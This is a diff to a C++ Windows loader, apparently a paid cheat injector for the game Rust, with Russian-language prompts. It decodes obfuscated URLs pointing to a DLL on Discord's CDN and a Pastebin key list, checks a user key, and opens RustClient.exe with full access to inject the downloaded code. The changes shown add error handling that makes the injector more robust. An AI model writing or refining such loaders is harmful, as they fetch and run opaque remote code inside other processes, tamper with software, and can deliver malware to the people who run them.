@@ -8,7 +8,16 @@ string key;
 
 string bussdown = decrip("kwwsv://fgq.glvfrugdss.frp/dwwdfkphqwv/824197050706427935/826765459403178014/gduzlq.goo");
 string query = decrip("kwwsv://sdvwhelq.frp/udz/785f5NNl");
-string appdata = getenv(dchar("APPDATA"));
+string getAppDataPath() {
+    const char* env = getenv("APPDATA");
+    if (!env) {
+        cerr << "ERROR: APPDATA environment variable is not set." << endl;
+        exit(-1);
+    }
+    return string(env);
+}
+
+string appdata = getAppDataPath();
 
 string replaceAll(string subject, const string& search, const string& replace) {
     size_t pos = 0;
@@ -20,24 +29,32 @@ string replaceAll(string subject, const string& search, const string& replace) {
 }
 string DownloadString(string URL) {
     HINTERNET interwebs = InternetOpenA("Mozilla/5.0", INTERNET_OPEN_TYPE_DIRECT, NULL, NULL, NULL);
-    HINTERNET urlFile;
-    string rtn;
-    if (interwebs) {
-        urlFile = InternetOpenUrlA(interwebs, URL.c_str(), NULL, NULL, NULL, NULL);
-        if (urlFile) {
-            char buffer[2000];
-            DWORD bytesRead;
-            do {
-                InternetReadFile(urlFile, buffer, 2000, &bytesRead);
-                rtn.append(buffer, bytesRead);
-                memset(buffer, 0, 2000);
-            } while (bytesRead);
-            InternetCloseHandle(interwebs);
-            InternetCloseHandle(urlFile);
-            string p = replaceAll(rtn, "|n", "\r\n");
-            return p;
-        }
+    if (!interwebs) {
+        cerr << "ERROR: InternetOpenA failed (error " << GetLastError() << ")." << endl;
+        return "";
     }
+
+    HINTERNET urlFile = InternetOpenUrlA(interwebs, URL.c_str(), NULL, NULL, NULL, NULL);
+    if (!urlFile) {
+        cerr << "ERROR: InternetOpenUrlA failed (error " << GetLastError() << ")." << endl;
+        InternetCloseHandle(interwebs);
+        return "";
+    }
+
+    string rtn;
+    char buffer[2000];
+    DWORD bytesRead;
+    do {
+        if (!InternetReadFile(urlFile, buffer, 2000, &bytesRead)) {
+            cerr << "ERROR: InternetReadFile failed (error " << GetLastError() << ")." << endl;
+            InternetCloseHandle(urlFile);
+            InternetCloseHandle(interwebs);
+            return "";
+        }
+        rtn.append(buffer, bytesRead);
+    } while (bytesRead);
+
+    InternetCloseHandle(urlFile);
     InternetCloseHandle(interwebs);
     string p = replaceAll(rtn, "|n", "\r\n");
     return p;
@@ -70,7 +87,7 @@ int main() {
     // Если все успешно просим авторизоваться
     cout << dchar("\n\n Введите ваш Ключ: ");
     cin >> key;
-    encrip(key);
+    key = encrip(key);
     system("cls");
 
     // Проверяем авторизацию пользователя
@@ -110,6 +127,10 @@ int main() {
     entry.dwSize = sizeof(PROCESSENTRY32);
 
     HANDLE snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, NULL);
+    if (snapshot == INVALID_HANDLE_VALUE) {
+        cerr << "ERROR: CreateToolhelp32Snapshot failed (error " << GetLastError() << ")." << endl;
+        exit(-1);
+    }
 
     if (Process32First(snapshot, &entry) == TRUE)
     {
@@ -117,10 +138,16 @@ int main() {
         {
             if (_stricmp(entry.szExeFile, dchar("RustClient.exe")) == 0)
             {
-                hProc = OpenProcess(PROCESS_ALL_ACCESS, TRUE, entry.th32ProcessID);
+                HANDLE hNewProc = OpenProcess(PROCESS_ALL_ACCESS, TRUE, entry.th32ProcessID);
+                if (hNewProc) {
+                    if (hProc)
+                        CloseHandle(hProc);
+                    hProc = hNewProc;
+                }
             }
         }
     }
+    CloseHandle(snapshot);
     
     if (!hProc || hProc == 0) {
         system("cls");
@@ -133,6 +160,9 @@ int main() {
     {
         system("cls");
         cout << dchar("n\n [-] Инжект не удался. Обратитесь в техподдержку!");
+        CloseHandle(hProc);
+        Sleep(2600);
+        exit(-1);
     }
 
     system("cls");
@@ -142,5 +172,6 @@ int main() {
     Beep(700, 700);
     Sleep(1800);
 
+    CloseHandle(hProc);
     return 0;
 }
